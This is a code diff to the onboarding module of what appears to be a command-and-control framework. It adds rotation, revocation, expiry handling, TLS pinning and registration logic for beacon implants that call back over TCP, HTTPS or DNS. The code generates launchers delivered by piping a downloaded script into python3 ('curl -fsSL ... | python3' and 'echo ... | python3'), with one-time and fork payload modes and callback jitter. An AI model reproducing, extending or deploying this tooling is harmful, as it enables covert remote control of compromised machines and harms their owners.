@@ -15,11 +15,12 @@ from .config_envelope import new_config_key, pack_config, packed_init, split_key
 from .config_runtime import RUNTIME_CONFIG_SOURCE
 from .crypto import open_seal, seal
 from .file_store import new_id, now_iso
-from .at_rest import write_encrypted_json
+from .at_rest import read_encrypted_json, write_encrypted_json
 from .onboarding_bootstrap import BOOTSTRAP_SOURCE
 from .onboarding_store import OnboardingStore
 from .onboarding_transports import get_onboarding_transport_source
 from .payload_builder import _DH_GENERATOR, _DH_PRIME, PayloadBuilder
+from .tls_manager import cert_fingerprint
 
 
 class OnboardingError(Exception):
@@ -78,6 +79,9 @@ class OnboardingManager:
                 checks.append({"id": rule.get("id", ""), "name": rule.get("name", ""), "plugin": rule.get("plugin", ""), "passed": False, "detail": "校验插件不可用"})
                 continue
             plugin_name = str(rule.get("plugin") or "")
+            if plugin_name != "onboard_ip" and (plugin_name not in values or values.get(plugin_name) is None):
+                checks.append({"id": rule.get("id", ""), "name": rule.get("name", ""), "plugin": plugin_name, "passed": False, "detail": "缺少对应的探针结果"})
+                continue
             value = client_ip if plugin_name == "onboard_ip" else values.get(plugin_name)
             try:
                 checks.append(module.evaluate(rule, value, client_ip))
@@ -237,6 +241,7 @@ class OnboardingManager:
             "expires_at": expires_at,
             "revoked": False,
             "_normal_launcher": source,
+            "launcher_hash": hashlib.sha256(source.encode("utf-8")).hexdigest(),
             "download_url": f"{self.runtime.data_plane.base_url}/p/{token}",
             "methods": methods or {},
         }
@@ -246,6 +251,236 @@ class OnboardingManager:
             pass
         path = self.download_dir / f"{token}.json"
         write_encrypted_json(path, self.runtime.settings.data_dir, {"record": record, "source": source})
+
+    def has_deployment(self, deployment_id: str) -> bool:
+        return bool((self.store.load().get("deployments") or {}).get(str(deployment_id)))
+
+    def _find_deployment(self, identifier: str) -> dict | None:
+        identifier = str(identifier or "")
+        deployments = self.store.load().get("deployments") or {}
+        if identifier in deployments:
+            return dict(deployments[identifier])
+        for record in deployments.values():
+            if isinstance(record, dict) and str(record.get("download_token") or "") == identifier:
+                return dict(record)
+        return None
+
+    def _deployment_tokens(self, deployment: dict) -> list[str]:
+        tokens = []
+        download_token = str(deployment.get("download_token") or "")
+        if download_token:
+            tokens.append(download_token)
+        deployment_id = str(deployment.get("deployment_id") or deployment.get("id") or "")
+        for token, record in list(self.runtime.active_payloads.items()):
+            if str(record.get("id") or "") == deployment_id or str(record.get("deployment_id") or "") == deployment_id:
+                if token not in tokens:
+                    tokens.append(token)
+        return tokens
+
+    def _cleanup_download_files(self, deployment: dict, keep_tokens: set[str] | None = None) -> None:
+        keep_tokens = keep_tokens or set()
+        deployment_id = str(deployment.get("deployment_id") or deployment.get("id") or "")
+        for token in self._deployment_tokens(deployment):
+            if token in keep_tokens:
+                continue
+            self.runtime.active_payloads.pop(token, None)
+            for path in (
+                self.runtime.settings.runtime_dir / "active_payloads" / f"{token}.json",
+                self.download_dir / f"{token}.json",
+            ):
+                try:
+                    path.unlink(missing_ok=True)
+                except OSError:
+                    pass
+        for token, record in list(self.runtime.active_payloads.items()):
+            if str(record.get("id") or "") == deployment_id and token not in keep_tokens:
+                self.runtime.active_payloads.pop(token, None)
+
+    def _sync_download_file(self, token: str, *, expires_at=None, revoked=None) -> None:
+        path = self.download_dir / f"{token}.json"
+        if not path.exists():
+            return
+        try:
+            data = read_encrypted_json(path, self.runtime.settings.data_dir) or {}
+            record = data.setdefault("record", {})
+            if expires_at is not None:
+                record["expires_at"] = expires_at
+            if revoked is not None:
+                record["revoked"] = bool(revoked)
+            write_encrypted_json(path, self.runtime.settings.data_dir, data)
+        except Exception:
+            pass
+
+    def update_payload_expiry(self, identifier: str, expires_at: float) -> dict | None:
+        deployment = self._find_deployment(identifier)
+        if not deployment:
+            return None
+        deployment_id = str(deployment.get("deployment_id") or deployment.get("id") or "")
+        token = str(deployment.get("download_token") or "")
+        def update(stored):
+            item = (stored.get("deployments") or {}).get(deployment_id)
+            if item:
+                item["expires_at"] = expires_at
+        self.store.update(update)
+        deployment["expires_at"] = expires_at
+        if token:
+            self._sync_download_file(token, expires_at=expires_at, revoked=False)
+        for active_token, record in list(self.runtime.active_payloads.items()):
+            if str(record.get("id") or "") == deployment_id or str(record.get("deployment_id") or "") == deployment_id:
+                record["expires_at"] = expires_at
+                record["revoked"] = False
+                self.runtime.active_payloads[active_token] = record
+                try:
+                    self.runtime._persist_active_payload(active_token, record, str(record.get("_normal_launcher") or ""))
+                except Exception:
+                    pass
+        return deployment
+
+    def revoke_deployment(self, identifier: str) -> dict | None:
+        deployment = self._find_deployment(identifier)
+        if not deployment:
+            return None
+        deployment_id = str(deployment.get("deployment_id") or deployment.get("id") or "")
+        tokens = self._deployment_tokens(deployment)
+        def update(stored):
+            item = (stored.get("deployments") or {}).get(deployment_id)
+            if item:
+                item["revoked"] = True
+                item["revoked_at"] = now_iso()
+                item["download_token"] = ""
+        self.store.update(update)
+        for token in tokens:
+            self._sync_download_file(token, revoked=True)
+        self._cleanup_download_files(deployment)
+        self._registered_tokens = None
+        return {"deployment_id": deployment_id, "revoked": True, "removed_tokens": tokens}
+
+    def rotate_payload(self, deployment_id: str) -> dict:
+        data = self.store.load()
+        raw = (data.get("deployments") or {}).get(str(deployment_id))
+        if not isinstance(raw, dict):
+            raise OnboardingError("onboarding deployment not found")
+        deployment = dict(raw)
+        old_tokens = self._deployment_tokens(deployment)
+        mode = str(deployment.get("mode") or "registration")
+        kind = "registration" if mode == "registration" else "one_time" if mode == "one_time" else "fork"
+        protocol = str(deployment.get("stage2_protocol") or "tcp").lower()
+        connect_host = str(deployment.get("connect_host") or "")
+        host = connect_host or str(deployment.get("stage2_host") or "127.0.0.1")
+        port = int(deployment.get("stage2_port") or 0)
+        deployment_token = secrets.token_urlsafe(32)
+        one_time_token = secrets.token_urlsafe(32) if mode in {"one_time", "fork"} else ""
+        one_time_id = new_id("fork_") if mode == "fork" else new_id("onetime_") if mode == "one_time" else ""
+        dh_private = secrets.randbelow(_DH_PRIME - 3) + 2
+        dh_server_pub = pow(_DH_GENERATOR, dh_private, _DH_PRIME)
+        options = deployment.get("stage2_options") or {}
+        dns_domain = str(deployment.get("dns_domain") or "")
+        if not dns_domain and protocol == "dns" and connect_host and not re.fullmatch(r"[0-9.]+", connect_host):
+            dns_domain = connect_host
+        config = {
+            "mode": mode,
+            "key_id": one_time_id if mode in {"one_time", "fork"} else deployment_id,
+            "beacon_id": one_time_id,
+            "protocol": protocol,
+            "host": host,
+            "port": port,
+            "dh_prime": str(_DH_PRIME),
+            "dh_generator": _DH_GENERATOR,
+            "dh_server_pub": str(dh_server_pub),
+            "dns_domain": dns_domain,
+            "dns_resolver": str(deployment.get("dns_resolver") or options.get("dns_resolver") or ""),
+            "dns_resolver_port": int(deployment.get("dns_resolver_port") or options.get("dns_resolver_port") or 53),
+        }
+        if mode in {"one_time", "fork"}:
+            config["one_time_id"] = one_time_id
+            config["one_time_token"] = one_time_token
+        else:
+            config["deployment_id"] = deployment_id
+            config["deployment_token"] = deployment_token
+        if protocol == "https":
+            config_dir = self.runtime.settings.config_dir
+            ca_path = config_dir / "ca.crt"
+            cert_path = config_dir / "server.crt"
+            trust_path = ca_path if ca_path.exists() else cert_path
+            if trust_path.exists():
+                config["tls_ca_pem"] = trust_path.read_text(encoding="utf-8")
+            if cert_path.exists():
+                try:
+                    config["tls_pin_sha256"] = cert_fingerprint(cert_path)
+                except Exception:
+                    pass
+        source = self._bootstrap_source(config)
+        launcher = self._launcher(source)
+        launcher_hash = hashlib.sha256(launcher.encode("utf-8")).hexdigest()
+        download_token = secrets.token_urlsafe(24)
+        download_url = f"{self.runtime.data_plane.base_url}/p/{download_token}"
+        builder = PayloadBuilder(self.runtime)
+        ca_pem = builder._download_ca_pem(download_url)
+        methods = {
+            "direct_echo": "echo '" + launcher + "' | python3",
+            "short_downloader": builder._short_loader(download_url, obfuscated=False, ca_pem=ca_pem),
+            "curl": builder._curl_command(download_url, ca_pem=ca_pem),
+        }
+        transient = {
+            "id": deployment_id,
+            "deployment_id": deployment_id,
+            "token": download_token,
+            "name": str(deployment.get("name") or "注册载荷"),
+            "payload_type": kind,
+            "listener_id": str(deployment.get("stage2_listener_id") or ""),
+            "protocol": protocol,
+            "host": host,
+            "port": port,
+            "download_url": download_url,
+            "size": len(launcher.encode("utf-8")),
+            "launcher_hash": launcher_hash,
+            "expires_at": float(deployment.get("expires_at") or 0),
+            "revoked": False,
+            "settings": deployment.get("settings") or {},
+            "methods": methods,
+            "obfuscated_methods": {"direct_echo": False, "short_downloader": False, "curl": False},
+            "obfuscated": False,
+            "_source": source,
+            "_normal_launcher": launcher,
+            "_obfuscated_launcher": "",
+            "_direct_echo_launcher": "",
+        }
+        def update(stored):
+            item = (stored.get("deployments") or {}).get(deployment_id)
+            if not item:
+                return
+            item.update({
+                "deployment_token_hash": hashlib.sha256(deployment_token.encode()).hexdigest(),
+                "one_time_token_hash": hashlib.sha256(one_time_token.encode()).hexdigest() if one_time_token else "",
+                "one_time_id": one_time_id,
+                "key_id": one_time_id if mode in {"one_time", "fork"} else deployment_id,
+                "download_token": download_token,
+                "download_url": download_url,
+                "dh_prime": str(_DH_PRIME),
+                "dh_generator": _DH_GENERATOR,
+                "dh_private": str(dh_private),
+                "dh_server_pub": str(dh_server_pub),
+                "stage2_options": options,
+                "dns_domain": dns_domain,
+                "revoked": False,
+            })
+            if mode in {"one_time", "fork"}:
+                item["used_instances"] = 0
+                item.pop("one_time_consumed_at", None)
+                item.pop("one_time_consumed_nonce", None)
+        self.store.update(update)
+        self._cleanup_download_files(deployment, keep_tokens={download_token})
+        self.runtime.active_payloads[download_token] = transient
+        try:
+            self.runtime._persist_active_payload(download_token, transient, launcher)
+        except Exception:
+            pass
+        self._write_download(download_token, launcher, kind, methods=methods, expires_at=float(deployment.get("expires_at") or 0))
+        result = PayloadBuilder.public(transient)
+        result["download_url"] = download_url
+        result["requires_redownload"] = True
+        self.runtime.store.event("payload.rotated", {"payload_id": deployment_id, "beacon_id": ""})
+        return result
 
     def _bootstrap_source(self, config: dict) -> str:
         root = Path(__file__).resolve().parent
@@ -290,6 +525,7 @@ class OnboardingManager:
             ttl_value = 0
         expires_at = 0 if ttl_value <= 0 else time.time() + max(30, ttl_value)
         mode = "fork" if kind == "fork" else "one_time" if kind == "one_time" else "registration"
+        stage2_options = stage2.get("options") or {}
         record = {
             "id": deployment_id,
             "deployment_id": deployment_id,
@@ -309,13 +545,16 @@ class OnboardingManager:
             "stage2_host": override_host or stage2.get("public_host") or stage2.get("host") or "127.0.0.1",
             "connect_host": override_host,
             "stage2_port": int(stage2["port"]),
+            "stage2_options": dict(stage2_options),
+            "dns_domain": str((override_host if override_host and str(stage2.get("protocol")).lower() == "dns" and not re.fullmatch(r"[0-9.]+", override_host) else "") or stage2_options.get("dns_domain") or stage2.get("dns_domain") or ""),
+            "dns_resolver": str(stage2_options.get("dns_resolver") or ""),
+            "dns_resolver_port": int(stage2_options.get("dns_resolver_port") or 53),
             "dh_prime": str(_DH_PRIME),
             "dh_generator": _DH_GENERATOR,
             "dh_private": str(dh_private),
             "dh_server_pub": str(dh_server_pub),
             "settings": settings,
         }
-        stage2_options = stage2.get("options") or {}
         config = {
             "mode": mode,
             "key_id": one_time_id if mode in {"one_time", "fork"} else deployment_id,
@@ -337,19 +576,29 @@ class OnboardingManager:
             config["deployment_id"] = deployment_id
             config["deployment_token"] = deployment_token
         if str(stage2.get("protocol")).lower() == "https":
-            cert_path = self.runtime.settings.config_dir / "server.crt"
+            config_dir = self.runtime.settings.config_dir
+            ca_path = config_dir / "ca.crt"
+            cert_path = config_dir / "server.crt"
+            trust_path = ca_path if ca_path.exists() else cert_path
+            if trust_path.exists():
+                config["tls_ca_pem"] = trust_path.read_text(encoding="utf-8")
             if cert_path.exists():
-                config["tls_ca_pem"] = cert_path.read_text(encoding="utf-8")
+                try:
+                    config["tls_pin_sha256"] = cert_fingerprint(cert_path)
+                except Exception:
+                    pass
         source = self._bootstrap_source(config)
         launcher = self._launcher(source)
+        launcher_hash = hashlib.sha256(launcher.encode("utf-8")).hexdigest()
         download_token = secrets.token_urlsafe(24)
         record["download_token"] = download_token
         record["download_url"] = f"{self.runtime.data_plane.base_url}/p/{download_token}"
         builder = PayloadBuilder(self.runtime)
+        ca_pem = builder._download_ca_pem(record["download_url"])
         methods = {
             "direct_echo": "echo '" + launcher + "' | python3",
-            "short_downloader": builder._short_loader(record["download_url"], obfuscated=False),
-            "curl": f'curl -fsSL "{record["download_url"]}" | python3',
+            "short_downloader": builder._short_loader(record["download_url"], obfuscated=False, ca_pem=ca_pem),
+            "curl": builder._curl_command(record["download_url"], ca_pem=ca_pem),
         }
         obfuscated_methods = {"direct_echo": False, "short_downloader": False, "curl": False}
         # Keep the bootstrap as a transient active payload so the existing
@@ -365,6 +614,10 @@ class OnboardingManager:
             "port": record["stage2_port"],
             "download_url": record["download_url"],
             "size": len(launcher.encode("utf-8")),
+            "launcher_hash": launcher_hash,
+            "expires_at": expires_at,
+            "revoked": False,
+            "deployment_id": deployment_id,
             "settings": settings,
             "methods": dict(methods),
             "obfuscated_methods": dict(obfuscated_methods),
@@ -388,6 +641,7 @@ class OnboardingManager:
             "host": record["stage2_host"],
             "port": record["stage2_port"],
             "size": len(launcher.encode("utf-8")),
+            "launcher_hash": launcher_hash,
             "download_url": record["download_url"],
             "methods": methods,
             "settings": settings,
@@ -428,14 +682,20 @@ class OnboardingManager:
             "max_concurrent_tasks": int(args.get("max_concurrent_tasks", 8)),
             "fallback_after_seconds": float(args.get("fallback_after_seconds", 300)),
         }
-        return self._create_download(
-            kind="one_time",
-            stage2_listener_id=str(args.get("listener_id", "")),
+        builder = PayloadBuilder(self.runtime)
+        return builder.generate_onetime(
+            listener_id=str(args.get("listener_id", "")),
             name=str(args.get("name", "一次性载荷")),
-            max_instances=1,
-            settings=settings,
+            public_url=args.get("public_url"),
+            public_host_override=str(args.get("public_host") or args.get("host") or ""),
+            fast_interval=settings["fast_interval"],
+            slow_interval=settings["slow_interval"],
+            finish_delay=settings["finish_delay"],
+            jitter=settings["jitter"],
+            max_concurrent_tasks=settings["max_concurrent_tasks"],
+            initial_interval=float(args.get("initial_interval", settings["fast_interval"])),
+            fallback_after_seconds=settings["fallback_after_seconds"],
             ttl_seconds=int(args.get("ttl_seconds", 0) or 0),
-            public_host=str(args.get("public_host") or args.get("host") or ""),
         )
 
     # ---------------- crypto / registration ----------------
@@ -631,16 +891,24 @@ class OnboardingManager:
         beacon_id = new_id("beacon_")
         instance_token = secrets.token_urlsafe(24)
         def mark_verified(stored):
-            item = stored.setdefault("registrations", {}).get(registration_id)
-            if item:
-                item.update({
-                    "status": "verified",
-                    "beacon_id": beacon_id,
-                    "instance_token": instance_token,
-                    "verified_at": now_iso(),
-                    "online_attempted": False,
-                })
-        self.store.update(mark_verified)
+            item = (stored.get("registrations") or {}).get(registration_id)
+            if not item or item.get("status") != "pending_verify":
+                return False
+            if not hmac.compare_digest(str(item.get("client_pub", "")), str(client_pub)):
+                return False
+            dep = (stored.get("deployments") or {}).get(str(item.get("deployment_id", "")))
+            if not dep or dep.get("revoked") or (float(dep.get("expires_at") or 0) and float(dep["expires_at"]) <= time.time()):
+                return False
+            item.update({
+                "status": "verified",
+                "beacon_id": beacon_id,
+                "instance_token": instance_token,
+                "verified_at": now_iso(),
+                "online_attempted": False,
+            })
+            return True
+        if not self.store.update(mark_verified):
+            return {"data": ""}
         return self._seal_response(key, {
             "phase": "registered",
             "registration_id": registration_id,
@@ -671,15 +939,40 @@ class OnboardingManager:
             return {"data": ""}
         if str(inner.get("beacon_id", "")) != str(registration.get("beacon_id", "")) or str(inner.get("instance_token", "")) != str(registration.get("instance_token", "")):
             return self._seal_response(key, {"phase": "rejected", "registration_id": registration_id, "checks": [{"name": "identity", "passed": False}]})
-        result = self._issue_stage2(registration, deployment, client_ip)
+        def reserve_online(stored):
+            item = (stored.get("registrations") or {}).get(registration_id)
+            if not item or item.get("status") != "verified" or item.get("online_attempted"):
+                return None
+            if not hmac.compare_digest(str(item.get("client_pub", "")), str(client_pub)):
+                return None
+            dep = (stored.get("deployments") or {}).get(str(item.get("deployment_id", "")))
+            if not dep or dep.get("revoked") or (float(dep.get("expires_at") or 0) and float(dep["expires_at"]) <= time.time()):
+                return None
+            used = int(dep.get("used_instances", 0) or 0)
+            max_instances = max(1, min(MAX_REGISTRATION_INSTANCES, int(dep.get("max_instances", 1) or 1)))
+            if used >= max_instances:
+                return None
+            dep["used_instances"] = used + 1
+            item["online_attempted"] = True
+            item["online_attempted_at"] = now_iso()
+            item["status"] = "online_pending"
+            return dict(item)
+        reserved = self.store.update(reserve_online)
+        if not reserved:
+            return {"data": ""}
+        result = self._issue_stage2(reserved, deployment, client_ip)
         if result.get("phase") == "online":
-            def mark_online_success(stored):
-                item = stored.setdefault("registrations", {}).get(registration_id)
-                if item:
-                    item["online_attempted"] = True
-                    item["online_attempted_at"] = now_iso()
-            self.store.update(mark_online_success)
             self._complete_registration(registration_id, result)
+        else:
+            def rollback_online(stored):
+                item = (stored.get("registrations") or {}).get(registration_id)
+                if item and item.get("status") == "online_pending":
+                    item["status"] = "verified"
+                    item["online_attempted"] = False
+                dep = (stored.get("deployments") or {}).get(str(reserved.get("deployment_id", "")))
+                if dep:
+                    dep["used_instances"] = max(0, int(dep.get("used_instances", 0) or 0) - 1)
+            self.store.update(rollback_online)
         return self._seal_response(key, result)
 
     def _complete_registration(self, registration_id: str, result: dict) -> None:
@@ -694,11 +987,9 @@ class OnboardingManager:
                 "instance_token": result.get("token", ""),
             })
             deployment = data.get("deployments", {}).get(registration.get("deployment_id"))
-            if deployment:
-                deployment["used_instances"] = int(deployment.get("used_instances", 0)) + 1
-                if deployment.get("mode") in {"one_time", "fork"}:
-                    deployment["revoked"] = True
-                    deployment["used_at"] = now_iso()
+            if deployment and deployment.get("mode") in {"one_time", "fork"}:
+                deployment["revoked"] = True
+                deployment["used_at"] = now_iso()
         self.store.update(update)
         if self._registered_tokens is not None:
             self._registered_tokens.add(str(result.get("token") or ""))
